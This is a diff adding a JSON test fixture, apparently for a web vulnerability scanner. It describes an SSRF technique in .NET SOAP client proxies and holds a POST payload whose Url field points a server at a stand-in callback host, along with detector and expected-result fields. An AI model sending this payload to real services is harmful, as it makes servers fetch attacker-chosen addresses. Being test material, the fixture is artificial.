@@ -1,0 +1,32 @@
+{
+ "id": "hacktricks-dotnet-soap-proxy-ssrf",
+ "source": "hacktricks",
+ "url": "https://hacktricks.wiki/en/network-services-pentesting/pentesting-web/dotnet-soap-wsdl-client-exploitation.html",
+ "technique": "The .NET SOAP client builds its WebRequest from a proxy Url the caller controls, and GetWebRequest() returns a scheme-agnostic request, so a Url element in the SOAP call makes the server fetch an address the caller chose and return what it served.",
+ "request": {
+  "method": "POST",
+  "path": "/Service.asmx",
+  "body": {
+   "Url": "https://callback.example/udjat"
+  }
+ },
+ "routes": {
+  "*": {
+   "behaviour": "ssrf_fetch"
+  }
+ },
+ "detector": "ssrf_url_fetch",
+ "profile": {
+  "routes": {
+   "ssrf": "/Service.asmx"
+  },
+  "fields": {
+   "url_field": "Url"
+  },
+  "objects": {
+   "callback_url": "https://callback.example/udjat"
+  }
+ },
+ "allow_state_change": true,
+ "expected": "confirmed"
+}
